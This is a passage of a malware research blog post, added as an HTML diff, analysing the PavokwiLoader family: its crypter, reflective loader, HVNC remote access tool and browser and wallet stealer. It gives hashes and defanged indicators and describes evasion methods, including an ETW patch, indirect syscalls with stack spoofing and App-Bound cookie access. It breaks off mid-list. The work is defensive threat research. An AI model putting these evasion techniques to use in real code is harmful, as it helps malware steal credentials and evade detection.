@@ -1,0 +1,1622 @@
+<!DOCTYPE html>
+<html lang="en"><head>
+  <meta charset="utf-8">
+  <meta http-equiv="X-UA-Compatible" content="IE=edge">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <meta name="twitter:card" content="summary_large_image" /><!-- Begin Jekyll SEO tag v2.9.1 -->
+<title>PavokwiLoader | OALABS Research</title>
+<meta name="generator" content="Jekyll v4.1.1" />
+<meta property="og:title" content="PavokwiLoader" />
+<meta property="og:locale" content="en_US" />
+<meta name="description" content="An HVNC RAT expands capabilities with stealer" />
+<meta name="twitter:description" property="og:description" content="An HVNC RAT expands capabilities with stealer" />
+<link rel="canonical" href="https://research.openanalysis.net/pavokwiloader/hvnc/rat/stealer/loader/2026/12/01/pavokwiloader.html" />
+<meta property="og:url" content="https://research.openanalysis.net/pavokwiloader/hvnc/rat/stealer/loader/2026/12/01/pavokwiloader.html" />
+<meta property="og:site_name" content="OALABS Research" />
+<meta property="og:type" content="article" />
+<meta property="article:published_time" content="2026-12-01T00:00:00+00:00" />
+<meta property="article:modified_time" content="2026-12-01T00:00:00+00:00" />
+<meta name="twitter:card" content="summary" />
+<meta name="twitter:title" content="PavokwiLoader" />
+<script type="application/ld+json">
+{"@context":"https://schema.org","@type":"BlogPosting","dateModified":"2026-12-01T00:00:00+00:00","datePublished":"2026-12-01T00:00:00+00:00","description":"An HVNC RAT expands capabilities with stealer","headline":"PavokwiLoader","mainEntityOfPage":{"@type":"WebPage","@id":"https://research.openanalysis.net/pavokwiloader/hvnc/rat/stealer/loader/2026/12/01/pavokwiloader.html"},"url":"https://research.openanalysis.net/pavokwiloader/hvnc/rat/stealer/loader/2026/12/01/pavokwiloader.html"}</script>
+<!-- End Jekyll SEO tag -->
+<link rel="stylesheet" href="/assets/css/style.css"><link type="application/atom+xml" rel="alternate" href="https://research.openanalysis.net/feed.xml" title="OALABS Research" /><link rel="shortcut icon" type="image/x-icon" href="/images/favicon.ico"><link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/Primer/15.2.0/primer.css" integrity="sha512-xTz2ys4coGAOz8vuV1NcQBkgVmKhsSEtjbqyMJbBHRplFuvKIUo6xhLHpAyPt9mfR6twHJgn9OgVLuqOvjeBhg==" crossorigin="anonymous" />
+<link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/5.14.0/css/all.min.css" integrity="sha512-1PKOgIY59xJ8Co8+NE6FZ+LOAZKjy+KY8iq0G4B3CyeY6wYHN3yt9PW0XpSriVlkMXe40PTKnXrLnZ9+fkDaog==" crossorigin="anonymous" />
+
+<script>
+function wrap_img(fn) {
+    if (document.attachEvent ? document.readyState === "complete" : document.readyState !== "loading") {
+        var elements = document.querySelectorAll(".post img");
+        Array.prototype.forEach.call(elements, function(el, i) {
+            if (el.getAttribute("title") && (el.className != "emoji")) {
+                const caption = document.createElement('figcaption');
+                var node = document.createTextNode(el.getAttribute("title"));
+                caption.appendChild(node);
+                const wrapper = document.createElement('figure');
+                wrapper.className = 'image';
+                el.parentNode.insertBefore(wrapper, el);
+                el.parentNode.removeChild(el);
+                wrapper.appendChild(el);
+                wrapper.appendChild(caption);
+            }
+        });
+    } else { document.addEventListener('DOMContentLoaded', fn); }
+}
+window.onload = wrap_img;
+</script>
+
+<script>
+    document.addEventListener("DOMContentLoaded", function(){
+    // add link icon to anchor tags
+    var elem = document.querySelectorAll(".anchor-link")
+    elem.forEach(e => (e.innerHTML = '<i class="fas fa-link fa-xs"></i>'));
+    });
+</script>
+</head>
+<body><header class="site-header">
+
+  <div class="wrapper"><a class="site-title" rel="author" href="/">OALABS Research</a><nav class="site-nav">
+        <input type="checkbox" id="nav-trigger" class="nav-trigger" />
+        <label for="nav-trigger">
+          <span class="menu-icon">
+            <svg viewBox="0 0 18 15" width="18px" height="15px">
+              <path d="M18,1.484c0,0.82-0.665,1.484-1.484,1.484H1.484C0.665,2.969,0,2.304,0,1.484l0,0C0,0.665,0.665,0,1.484,0 h15.032C17.335,0,18,0.665,18,1.484L18,1.484z M18,7.516C18,8.335,17.335,9,16.516,9H1.484C0.665,9,0,8.335,0,7.516l0,0 c0-0.82,0.665-1.484,1.484-1.484h15.032C17.335,6.031,18,6.696,18,7.516L18,7.516z M18,13.516C18,14.335,17.335,15,16.516,15H1.484 C0.665,15,0,14.335,0,13.516l0,0c0-0.82,0.665-1.483,1.484-1.483h15.032C17.335,12.031,18,12.695,18,13.516L18,13.516z"/>
+            </svg>
+          </span>
+        </label>
+
+        <div class="trigger"><a class="page-link" href="/categories/">Tags</a></div>
+      </nav></div>
+</header>
+<main class="page-content" aria-label="Content">
+      <div class="wrapper">
+        <article class="post h-entry" itemscope itemtype="http://schema.org/BlogPosting">
+
+  <header class="post-header">
+    <h1 class="post-title p-name" itemprop="name headline">PavokwiLoader</h1><p class="page-description">An HVNC RAT expands capabilities with stealer</p><p class="post-meta post-meta-title"><time class="dt-published" datetime="2026-12-01T00:00:00+00:00" itemprop="datePublished">
+        Dec 1, 2026
+      </time>
+       • <span class="read-time" title="Estimated read time">
+    
+    
+      29 min read
+    
+</span></p>
+
+    
+      <p class="category-tags"><i class="fas fa-tags category-tags-icon"></i></i> 
+      
+        <a class="category-tags-link" href="/categories/#pavokwiloader">pavokwiloader</a>
+        &nbsp;
+      
+        <a class="category-tags-link" href="/categories/#hvnc">hvnc</a>
+        &nbsp;
+      
+        <a class="category-tags-link" href="/categories/#rat">rat</a>
+        &nbsp;
+      
+        <a class="category-tags-link" href="/categories/#stealer">stealer</a>
+        &nbsp;
+      
+        <a class="category-tags-link" href="/categories/#loader">loader</a>
+        
+      
+      </p>
+    
+
+    
+      
+        <div class="pb-5 d-flex flex-justify-left">
+            <div class="px-2">
+                <a href="https://www.youtube.com/c/OALabs" role="button" target="_blank">
+                    <img class="notebook-badge-image" src="https://img.shields.io/badge/-YouTube-FF0000" alt="Join us on YouTube">
+                </a>
+            </div>
+            <div class="px-2">
+                <a href="https://www.twitch.tv/oalabslive" role="button" target="_blank">
+                    <img class="notebook-badge-image" src="https://img.shields.io/twitch/status/oalabslive?style=social" alt="Join us on Twitch">
+                </a>
+            </div>
+            <div class="px-2">
+                <a href="https://discord.gg/cw4U3WHvpn" role="button" target="_blank">
+                    <img class="notebook-badge-image" src="https://img.shields.io/badge/-Join Our Discord-blueviolet" alt="Join Discord">
+                </a>
+            </div>
+            <div class="px-2">
+                <a href="https://www.patreon.com/oalabs" role="button" target="_blank">
+                    <img class="notebook-badge-image" src="https://img.shields.io/badge/-OALABS Patreon-FF424D" alt="Support us on Patreon">
+                </a>
+            </div>
+          <div class="px-2">
+
+    <a href="https://github.com/OALabs/research/tree/master/_notebooks/2026-12-01-pavokwiloader.ipynb" role="button" target="_blank">
+<img class="notebook-badge-image" src="/assets/badges/github.svg" alt="View On GitHub">
+    </a>
+</div>
+
+          
+          
+          
+        </div>
+      </header>
+
+  <div class="post-content e-content" itemprop="articleBody">
+    <ul id="toc" class="section-nav">
+<li class="toc-entry toc-h2"><a href="#Overview">Overview </a>
+<ul>
+<li class="toc-entry toc-h3"><a href="#Key-points">Key points </a></li>
+<li class="toc-entry toc-h3"><a href="#Name">Name </a></li>
+<li class="toc-entry toc-h3"><a href="#Timeline">Timeline </a></li>
+</ul>
+</li>
+<li class="toc-entry toc-h2"><a href="#Samples">Samples </a></li>
+<li class="toc-entry toc-h2"><a href="#Analysis">Analysis </a>
+<ul>
+<li class="toc-entry toc-h3"><a href="#Delivery">Delivery </a></li>
+<li class="toc-entry toc-h3"><a href="#Infection-Chain">Infection Chain </a></li>
+<li class="toc-entry toc-h3"><a href="#Loader">Loader </a></li>
+<li class="toc-entry toc-h3"><a href="#HVNC">HVNC </a>
+<ul>
+<li class="toc-entry toc-h4"><a href="#Toolkit">Toolkit </a></li>
+<li class="toc-entry toc-h4"><a href="#Network">Network </a></li>
+<li class="toc-entry toc-h4"><a href="#Hidden-Desktop-and-Browser-Takeover">Hidden Desktop and Browser Takeover </a></li>
+<li class="toc-entry toc-h4"><a href="#File-Manager,-Shell-and-Process-Control">File Manager, Shell and Process Control </a></li>
+<li class="toc-entry toc-h4"><a href="#Modules-and-Injection">Modules and Injection </a></li>
+<li class="toc-entry toc-h4"><a href="#Persistence">Persistence </a></li>
+<li class="toc-entry toc-h4"><a href="#Commands">Commands </a></li>
+</ul>
+</li>
+<li class="toc-entry toc-h3"><a href="#Injector">Injector </a></li>
+<li class="toc-entry toc-h3"><a href="#Stealer">Stealer </a></li>
+<li class="toc-entry toc-h3"><a href="#Versions">Versions </a></li>
+<li class="toc-entry toc-h3"><a href="#Decoding-the-Strings">Decoding the Strings </a></li>
+</ul>
+</li>
+<li class="toc-entry toc-h2"><a href="#IOCs">IOCs </a>
+<ul>
+<li class="toc-entry toc-h3"><a href="#Network">Network </a></li>
+<li class="toc-entry toc-h3"><a href="#Host">Host </a></li>
+<li class="toc-entry toc-h3"><a href="#File-Traits">File Traits </a></li>
+</ul>
+</li>
+</ul><!--
+#################################################
+### THIS FILE WAS AUTOGENERATED! DO NOT EDIT! ###
+#################################################
+# file to edit: _notebooks/2026-12-01-pavokwiloader.ipynb
+-->
+
+<div class="container" id="notebook-container">
+        
+<div class="cell border-box-sizing text_cell rendered">
+<div class="inner_cell">
+<div class="text_cell_render border-box-sizing rendered_html">
+<h2 id="Overview">
+<a class="anchor" href="#Overview" aria-hidden="true"><span class="octicon octicon-link"></span></a>Overview<a class="anchor-link" href="#Overview"> </a>
+</h2>
+<p>PavokwiLoader is a malware loader that delivers an HVNC remote access tool and a stealer. Malbear Labs published the first public analysis of the family in September 2026 (<a href="https://malbearlabs.com/posts/novel-malware-built-to-survive-the-analyst">Novel Malware Built to Survive the Analyst</a>) where they focused on the loader and the HVNC component, they also christened the malware "PavokwiLoader". Based on the Malbear research we have collected an additional <a href="https://pivot.unpac.me/?graph=0a0cc4f7-4a0a-4a16-a2e6-0dc2f7164388">41 builds spanning July to November 2026</a>. This collection revealed an additional stealer payload, and two new versions of the HVNC tool.</p>
+<p>Every sample starts as a large x64 EXE that poses as downloadable software. The software is in fact a crypter that unpacks a reflective loader, and the loader starts one of two payloads:</p>
+<ul>
+<li>
+<p><strong>HVNC</strong>, a remote access tool built around a hidden desktop. The operator drives a real browser on a desktop the victim cannot see, with the victim's cookies and saved logins. It also has a file manager, a remote shell, an in-memory module loader and five persistence methods.</p>
+</li>
+<li>
+<p><strong>The stealer</strong>, a DLL that an injector loads into each installed browser. It takes saved passwords, cookies and the browsers' own encryption keys, plus Telegram sessions and 38 wallet, password manager and two-factor apps. It uploads everything to the same servers the HVNC uses.</p>
+</li>
+</ul>
+<h3 id="Key-points">
+<a class="anchor" href="#Key-points" aria-hidden="true"><span class="octicon octicon-link"></span></a>Key points<a class="anchor-link" href="#Key-points"> </a>
+</h3>
+<ul>
+<li>
+<p><strong>Two payloads, one toolkit.</strong> The HVNC and the stealer share code: indirect syscalls with call-stack spoofing, process creation under a spoofed <code>explorer.exe</code> parent, a Sophos HitmanPro.Alert check that changes how code is injected, and an ETW bypass.</p>
+</li>
+<li>
+<p><strong>Browser takeover.</strong> The HVNC clones the victim's browser profile onto its hidden desktop. Given a key supplied by the operator, it rewrites the clone so the hidden browser can read cookies protected by Chrome's App-Bound Encryption.</p>
+</li>
+<li>
+<p><strong>Keys from inside the browser.</strong> The stealer runs inside the real browser process and asks the browser's own elevation service to decrypt the App-Bound key. Its Chromium code is derived from the public <a href="https://github.com/xaitax/Chrome-App-Bound-Encryption-Decryption">ChromElevator</a> project.</p>
+</li>
+<li>
+<p><strong>Built to resist analysis.</strong> Every string is encrypted with a per-build key, API and command names are hashed, the HVNC carries its own TLS 1.3 client on raw AFD sockets, and the loader wipes the payload's PE header from memory 50 ms after start.</p>
+</li>
+<li>
+<p><strong>Active development.</strong> The HVNC went through three versions in five months. Later builds add clipboard theft, a <code>paste</code> command, a rewritten network stack and a launcher for Python modules.</p>
+</li>
+<li>
+<p><strong>Short-lived infrastructure.</strong> The 41 builds use 11 C2 domains, all registered at Ultahost and fronted by Cloudflare.</p>
+</li>
+</ul>
+<h3 id="Name">
+<a class="anchor" href="#Name" aria-hidden="true"><span class="octicon octicon-link"></span></a>Name<a class="anchor-link" href="#Name"> </a>
+</h3>
+<p>We keep the name PavokwiLoader for the whole family and use these names for its parts:</p>
+<table>
+<thead>
+<tr>
+<th>Component</th>
+<th>Role</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Crypter</td>
+<td>Outer EXE that poses as downloadable software and decrypts the loader</td>
+</tr>
+<tr>
+<td>Loader</td>
+<td>Reflective x64 DLL that maps and starts the payload</td>
+</tr>
+<tr>
+<td>HVNC</td>
+<td>Hidden-desktop remote access tool</td>
+</tr>
+<tr>
+<td>Injector</td>
+<td>Starts each installed browser and loads the stealer into it</td>
+</tr>
+<tr>
+<td>Stealer</td>
+<td>Browser, wallet and Telegram stealer DLL (<code>chrome_decrypt.dll</code>)</td>
+</tr>
+</tbody>
+</table>
+<h3 id="Timeline">
+<a class="anchor" href="#Timeline" aria-hidden="true"><span class="octicon octicon-link"></span></a>Timeline<a class="anchor-link" href="#Timeline"> </a>
+</h3>
+<table>
+<thead>
+<tr>
+<th>Date</th>
+<th>Event</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>2026-07-13 to 07-18</td>
+<td>The first C2 domains are registered at Ultahost</td>
+</tr>
+<tr>
+<td>2026-07-14 to 07-27</td>
+<td>Version 1 crypters first seen</td>
+</tr>
+<tr>
+<td>2026-08-01 to 11-01</td>
+<td>Version 2 crypters first seen</td>
+</tr>
+<tr>
+<td>2026-08-20 to 09-22</td>
+<td>Crypters carrying the stealer first seen</td>
+</tr>
+<tr>
+<td>2026-09-22</td>
+<td>Malbear Labs publishes the first analysis (a version 1 build)</td>
+</tr>
+<tr>
+<td>2026-10-12</td>
+<td>Two new C2 domains registered for a version 3 build</td>
+</tr>
+<tr>
+<td>2026-10-13</td>
+<td>Generation 2 loader carrying that version 3 build first seen</td>
+</tr>
+<tr>
+<td>2026-11-03 to 11-18</td>
+<td>Version 3 crypters first seen</td>
+</tr>
+</tbody>
+</table>
+<p>The first-seen dates are the earliest public-service submissions of the crypters. They show when builds were in circulation. They do not date the builds.</p>
+
+</div>
+</div>
+</div>
+<div class="cell border-box-sizing text_cell rendered">
+<div class="inner_cell">
+<div class="text_cell_render border-box-sizing rendered_html">
+<h2 id="Samples">
+<a class="anchor" href="#Samples" aria-hidden="true"><span class="octicon octicon-link"></span></a>Samples<a class="anchor-link" href="#Samples"> </a>
+</h2>
+<p>Of our 41 crypters, 38 deliver the HVNC and 3 deliver the injector and stealer. The table lists one sample per component and version. All of them are on UnpacMe, where the full chain can be inspected.</p>
+<table>
+<thead>
+<tr>
+<th>SHA256</th>
+<th>Description</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><a href="https://www.unpac.me/results/887e3416-a91b-4233-9b7f-9a456ab3c011?hash=5cb25ff89dde993421a3a1fdaadceb55ef9a615be089b92ce2168f6d2874221b#/">5cb25ff89dde993421a3a1fdaadceb55ef9a615be089b92ce2168f6d2874221b</a></td>
+<td>Crypter (fake vendor "Raldyo Software"), delivers HVNC version 2</td>
+</tr>
+<tr>
+<td><a href="https://www.unpac.me/results/9a79c5f0-f32d-44c1-a7e6-ff7b46159cf2?hash=f4483160335a1a97c25a370313e491e1f383fce4669493505a5d64674be51d6e#/">f4483160335a1a97c25a370313e491e1f383fce4669493505a5d64674be51d6e</a></td>
+<td>Loader decrypted from that crypter</td>
+</tr>
+<tr>
+<td><a href="https://www.unpac.me/results/b150442d-e9f5-4274-9cbc-7b0d26c9bcfb?hash=16354c21171dd32d13ac0ba63bf0470801c80f03f5fb097ce3cdba7a20c7000c#/">16354c21171dd32d13ac0ba63bf0470801c80f03f5fb097ce3cdba7a20c7000c</a></td>
+<td>Generation 2 loader, which carries a complete crypter instead of a payload</td>
+</tr>
+<tr>
+<td><a href="https://www.unpac.me/results/20d7cedf-19d9-4852-b849-c56296057c9f?hash=29900378bdf3d7b8c95224a4fed03148bd2e523d8b931557f75bd1552dfea3aa#/">29900378bdf3d7b8c95224a4fed03148bd2e523d8b931557f75bd1552dfea3aa</a></td>
+<td>HVNC version 1, build <code>g3</code> (the build Malbear Labs analysed)</td>
+</tr>
+<tr>
+<td><a href="https://www.unpac.me/results/5e01096b-7a21-4077-838e-394681a92c4e?hash=92df17cb94b77374408e52e2f1ed3b994f04e42bb2b2d8f2b9d235e4b4ae537c#/">92df17cb94b77374408e52e2f1ed3b994f04e42bb2b2d8f2b9d235e4b4ae537c</a></td>
+<td>HVNC version 2, build <code>070</code>
+</td>
+</tr>
+<tr>
+<td><a href="https://www.unpac.me/results/609516b4-668d-461a-9d9e-d7d06196531d?hash=7920ea69b0d7cd7eb02e95a70ab3b836c7e9959439e48470942b3eb2759709f4#/">7920ea69b0d7cd7eb02e95a70ab3b836c7e9959439e48470942b3eb2759709f4</a></td>
+<td>HVNC late version 2, build <code>001</code> (adds clipboard theft and the network rewrite)</td>
+</tr>
+<tr>
+<td><a href="https://www.unpac.me/results/6db393b8-d18a-4187-9dfa-f441b2b76ffa?hash=9fd4ddd874d4f0c4b081f0d53d698cd703f39cdbab34f415a926b0ca82ae0590#/">9fd4ddd874d4f0c4b081f0d53d698cd703f39cdbab34f415a926b0ca82ae0590</a></td>
+<td>HVNC version 3, build <code>111</code> (adds the Python module launcher)</td>
+</tr>
+<tr>
+<td><a href="https://www.unpac.me/results/d1ee1904-8b1a-406b-8940-9c681d30b7ad?hash=e883c7ddfa7558eaa63445e4ca5014771207b6efe28d87aa112665a94cc431cf#/">e883c7ddfa7558eaa63445e4ca5014771207b6efe28d87aa112665a94cc431cf</a></td>
+<td>Injector, build <code>001</code> (with the HitmanPro.Alert check)</td>
+</tr>
+<tr>
+<td><a href="https://www.unpac.me/results/c9522823-fb59-4941-b1e3-f3fb649a19ee?hash=58272495220838a02d8cc65659503244776236ec55d9a1efacf3c2752d1e65a7#/">58272495220838a02d8cc65659503244776236ec55d9a1efacf3c2752d1e65a7</a></td>
+<td>Stealer DLL decrypted from that injector</td>
+</tr>
+</tbody>
+</table>
+
+</div>
+</div>
+</div>
+<div class="cell border-box-sizing text_cell rendered">
+<div class="inner_cell">
+<div class="text_cell_render border-box-sizing rendered_html">
+<h2 id="Analysis">
+<a class="anchor" href="#Analysis" aria-hidden="true"><span class="octicon octicon-link"></span></a>Analysis<a class="anchor-link" href="#Analysis"> </a>
+</h2>
+<h3 id="Delivery">
+<a class="anchor" href="#Delivery" aria-hidden="true"><span class="octicon octicon-link"></span></a>Delivery<a class="anchor-link" href="#Delivery"> </a>
+</h3>
+<p>We have observed <a href="https://pivot.unpac.me/?graph=970b9f58-2fae-4e10-aa62-762bb9f1d6dd">multiple drop sites</a> for the packed initial stage which masquerade as downloaders for legitimate software.</p>
+<table>
+<thead>
+<tr>
+<th>File</th>
+<th>Drop Site</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>MifithteDispatcher.exe</td>
+<td>http[:]//104.238.140[.]55/</td>
+</tr>
+<tr>
+<td>PaphvuModule.exe</td>
+<td>https[:]//www.dsaudit[.]co[.]th/wp-includes/js/</td>
+</tr>
+<tr>
+<td>ZateEngine.exe</td>
+<td>https[:]//diftepetlixpa[.]org/css/fonts/revicons/</td>
+</tr>
+<tr>
+<td>PithnoModule.exe</td>
+<td>https[:]//thu-iphone-07[.]cfd/</td>
+</tr>
+<tr>
+<td>TispciphraLoader.exe</td>
+<td>https[:]//thu-iphone-07[.]cfd/</td>
+</tr>
+<tr>
+<td>KovoDispatcher.exe</td>
+<td>https[:]//diftepetlixpa[.]org/css/revolution/</td>
+</tr>
+</tbody>
+</table>
+<p>The one campaign had file names and version resources that pointed to fake downloads of "unlock" and cracked-utility tools:</p>
+<ul>
+<li>
+<p>Three crypters carry the version resource <strong>Unlock Kit Pro</strong> with original file names <code>Unlock_Kit-Pro_v4.2.exe</code>, <code>Unlock_Kit-Pro_v4.3.exe</code> and <code>Unlock_Kit-Pro_v4.5.exe</code>.</p>
+</li>
+<li>
+<p>File names seen in the wild include <code>UnlockKit_pro.exe</code>, a series from <code>Unlock_Kit-Pro_v3.4</code> to <code>v5.1</code>, and <code>ToolsUnlock_v15.7</code> / <code>ToolsUnlock_v16.5</code>.</p>
+</li>
+<li>
+<p>Most crypters use a made-up vendor and a generic role, such as "Raldyo Software / Raldyo Runtime" or "Tugu Solutions / Tugu Bridge". Two use "SampleCorp / SampleApp", which looks like a builder default.</p>
+</li>
+</ul>
+<p>We also observed the crypter being <a href="https://loaderinsight.agency/?p=payload_view&amp;hash=b94b70046e323522ca68d639e893cbfffc386940977cef0e58f74781565fef35">dropped via Vidar</a> thanks to the visibility provided by our partners at the <a href="https://loaderinsight.agency/">Loader Insight Agency</a>.</p>
+<p>The crypter is the outer x64 EXE: 1.6 to 3.8 MB, mostly junk CSS and JavaScript text in <code>.rdata</code>, with a fake vendor version resource. It decrypts the loader with a ChaCha-style cipher whose constants change in every build, then maps the loader and enters it.</p>
+<h3 id="Infection-Chain">
+<a class="anchor" href="#Infection-Chain" aria-hidden="true"><span class="octicon octicon-link"></span></a>Infection Chain<a class="anchor-link" href="#Infection-Chain"> </a>
+</h3>
+<pre><code> crypter (fake unlock tool EXE)
+   |
+   | decrypts and maps
+   |
+   v
+ loader (reflective x64 DLL, carries the payload as its own sections)
+   |
+   | 
+   | rebuilds imports, patches ETW, wipes the payload header after 50 ms
+   |   
+   | 
+   +--&gt; HVNC  (38 builds)
+   |
+   +--&gt; injector --&gt; starts each installed browser
+                 --&gt; stealer DLL inside the browser  (3 builds)</code></pre>
+<p>One sample adds a layer: a second-generation loader carries a complete crypter, which decrypts a normal loader and a version 3 HVNC.</p>
+<h3 id="Loader">
+<a class="anchor" href="#Loader" aria-hidden="true"><span class="octicon octicon-link"></span></a>Loader<a class="anchor-link" href="#Loader"> </a>
+</h3>
+<p>The loader is an x64 DLL with EntryPoint 0 and ImageBase <code>0x13FFF0000</code>. It has a <code>.pad</code> section and carries the payload as its own sections: the payload's PE header sits in a section with a random name at RVA <code>0x10000</code>, and the payload's code and data follow. Once the crypter finishes, the payload is in clear inside the loader.</p>
+<p>The crypter enters the loader's stub with a pointer to a parameter block in the loader's last section. The block starts with the magic <code>0xDF8C3A24</code> and holds the payload's entry point, its import, exception and IAT directories, the RVA and size of its PE header, and a section table. The loader finds its own base by subtracting the block's RVA, stored at <code>+0x40</code>, from the block's address.</p>
+<p>The stub then:</p>
+<ol>
+<li>
+<p>Resolves ntdll and kernel32 functions by hash, with a seed and prime that change per build.</p>
+</li>
+<li>
+<p>Loads every import of the payload with <code>LdrLoadDll</code> and <code>LdrGetProcedureAddress</code>.</p>
+</li>
+<li>
+<p>Patches ETW. It registers a vectored exception handler, then sets a hardware breakpoint on <code>EtwEventWrite</code> through indirect <code>ZwGetContextThread</code> / <code>ZwSetContextThread</code> calls. When the breakpoint fires, the handler fakes a successful return (<code>Rax = 0</code>, <code>Rip = [Rsp]</code>, <code>Rsp += 8</code>), so events are dropped.</p>
+</li>
+<li>
+<p>Sets <code>PEB-&gt;ImageBaseAddress</code> to the payload's base, so the payload looks like the main image of the process.</p>
+</li>
+<li>
+<p>Creates a timer queue timer with a 50 ms due time. Its callback overwrites the payload's PE header with random bytes from an <code>rdtsc</code>-seeded generator. A memory dump taken after start-up therefore has no valid header for the payload.</p>
+</li>
+<li>
+<p>Calls the payload's entry point, or <code>DllMain(base, DLL_PROCESS_ATTACH, 0)</code> for a DLL payload.</p>
+</li>
+</ol>
+<h3 id="HVNC">
+<a class="anchor" href="#HVNC" aria-hidden="true"><span class="octicon octicon-link"></span></a>HVNC<a class="anchor-link" href="#HVNC"> </a>
+</h3>
+<p>The HVNC is an x64 EXE of 0.65 to 1.1 MB. It runs four threads: an <code>agent</code> control channel, a <code>file_agent</code> file channel, a <code>stream_agent</code> video channel and a browser worker. It has no single-instance check and no start-up delay.</p>
+<h4 id="Toolkit">
+<a class="anchor" href="#Toolkit" aria-hidden="true"><span class="octicon octicon-link"></span></a>Toolkit<a class="anchor-link" href="#Toolkit"> </a>
+</h4>
+<ul>
+<li>
+<p><strong>Strings.</strong> Every string is encrypted with ChaCha20, using a 48-byte block of custom constants and key and a 12-byte nonce, all unique to each build. Each string has its own block counter, passed to a wrapper at every call site; the plaintext is freed right after use. Tables of <code>{pointer, length, counter}</code> descriptors hold the C2 list, the browser table and a few others. See <a href="#Decoding-the-Strings">Decoding the Strings</a> below.</p>
+</li>
+<li>
+<p><strong>API and command hashing.</strong> Windows functions, module names and the inbound C2 commands are matched by a case-insensitive FNV-1a variant with seed <code>0xD4A1BF6B</code> and prime <code>0x7E6132FF</code>. Both values are the same in every build we have, so command hashes are stable across the family.</p>
+</li>
+<li>
+<p><strong>Indirect syscalls.</strong> At start-up the HVNC lists the <code>Zw</code> exports of ntdll, sorts them by address to work out syscall numbers, and fills a table of 52 syscalls. Each slot gets a random <code>syscall; ret</code> gadget from ntdll. GUI work uses 13 win32u syscalls the same way (19 in later builds).</p>
+</li>
+<li>
+<p><strong>Call-stack spoofing.</strong> Before each indirect syscall, the invoker points <code>rbp</code> at a fake chain of frames that ends in <code>ret</code> instructions inside kernel32 and ntdll. Tools that walk frame pointers see a plausible stack.</p>
+</li>
+<li>
+<p><strong>C2 list.</strong> The C2 table holds three <code>wss://</code> URLs; in every build we have, the second and third are the same. In build <code>070</code> the list is shuffled at start-up with a Fisher-Yates shuffle seeded from a stack address, so the order changes from run to run.</p>
+</li>
+</ul>
+<h4 id="Network">
+<a class="anchor" href="#Network" aria-hidden="true"><span class="octicon octicon-link"></span></a>Network<a class="anchor-link" href="#Network"> </a>
+</h4>
+<p>The HVNC opens raw TCP sockets directly through the Windows AFD driver (AFD.sys) and runs its own TLS 1.3 client on top. This appears to be an attempt to bypass the higher level networking stack in Windows and is likely an attempt at evading detection. The ClientHello offers a single cipher suite (<code>TLS_AES_128_GCM_SHA256</code>) with the x25519 and secp256r1 groups, which gives the JA3 <code>c195af5d97d6ca29871bcc87062ad987</code>. It does not check the server certificate.</p>
+<p>Names are resolved over DNS-over-HTTPS by POSTing to 8.8.8.8 and 1.1.1.1 by IP. There is also a dead-drop fallback: it reads the TXT record of <code>google.com</code> over DoH, Base64-decodes it, XORs it with a 32-byte key and parses the result as a C2 URL. The domain is hard-coded to <code>google.com</code> in every build we have, so this path cannot produce a working URL. It only runs after every C2 has failed and before the first successful registration.</p>
+<p>Each channel opens its own WebSocket session (<code>GET /ws</code>) and registers with a message of the form <code>register,&lt;client id&gt;,&lt;role&gt;,&lt;nonce&gt;,&lt;hash&gt;</code>:</p>
+<ul>
+<li>
+<p>The client ID is the time in milliseconds followed by the first 16 characters of the MachineGuid.</p>
+</li>
+<li>
+<p>The role is <code>agent</code>, <code>file_agent</code> or <code>stream_agent</code>.</p>
+</li>
+<li>
+<p>The hash is an FNV-1a-64 value keyed with the hard-coded secret <code>DGnk_24598AWE*&amp;</code>.</p>
+</li>
+</ul>
+<p>Messages are comma-separated text frames of the form <code>&lt;type&gt;,&lt;payload&gt;</code>. Structured data such as the host identity, browser profiles, tab lists and directory listings is sent as Base64-encoded JSON. In <code>log,&lt;subject&gt;,&lt;value&gt;</code> messages the value is Base64-encoded. Video frames are sent as raw binary messages on the <code>stream_agent</code> channel.</p>
+<p>In versions 1 and 2 the <code>Sec-WebSocket-Key</code> is fixed per build (<code>nFbk+fuZXUib+CAQ6BP1Xw==</code> in build <code>070</code>) and the server's <code>Sec-WebSocket-Accept</code> is never checked. Those versions also read the proxy settings from the registry and tunnel with <code>CONNECT</code> when a proxy is set. Late version 2 replaced this stack; see <a href="#Versions">Versions</a>.</p>
+<h4 id="Hidden-Desktop-and-Browser-Takeover">
+<a class="anchor" href="#Hidden-Desktop-and-Browser-Takeover" aria-hidden="true"><span class="octicon octicon-link"></span></a>Hidden Desktop and Browser Takeover<a class="anchor-link" href="#Hidden-Desktop-and-Browser-Takeover"> </a>
+</h4>
+<p><code>hvnc:start</code> creates a desktop named <code>D1</code>, <code>D2</code> and so on, and starts a program on it. The capture thread joins that desktop. It composes a frame from each visible window with <code>PrintWindow</code> and GDI calls made through win32u syscalls, and encodes it as JPEG at quality 65. Unchanged frames are dropped. Input commands are delivered as posted window messages, with hit-testing so that clicks land on the right child window.</p>
+<p>Sessions run in one of four modes. <code>settings</code> starts the first three; <code>vnc:start</code> starts the fourth:</p>
+<table>
+<thead>
+<tr>
+<th>Mode</th>
+<th>What happens</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>headless</td>
+<td>A browser driven over the Chrome DevTools Protocol on <code>127.0.0.1:9222</code>
+</td>
+</tr>
+<tr>
+<td><code>hvnc</code></td>
+<td>The victim's profile is cloned to <code>%TEMP%\Profile_&lt;name&gt;</code> and the browser starts on the hidden desktop</td>
+</tr>
+<tr>
+<td><code>hvnc_original</code></td>
+<td>Every running instance of the victim's browser is killed and it is restarted on the hidden desktop with the real profile</td>
+</tr>
+<tr>
+<td>VNC (<code>vnc:start</code>)</td>
+<td>The visible desktop is mirrored and input is sent with <code>SendInput</code>
+</td>
+</tr>
+</tbody>
+</table>
+<p>The profile clone copies the whole profile except caches and session files. The clone is never deleted, so <code>%TEMP%\Profile_*</code> folders stay behind.</p>
+<p>When the operator supplies a 32-byte key with the session, the HVNC prepares the clone so the hidden browser can read App-Bound-protected data:</p>
+<ol>
+<li>
+<p>It wraps the operator's key with <code>CryptProtectData</code> and writes it to the clone's <code>Local State</code> as the <code>encrypted_key</code>.</p>
+</li>
+<li>
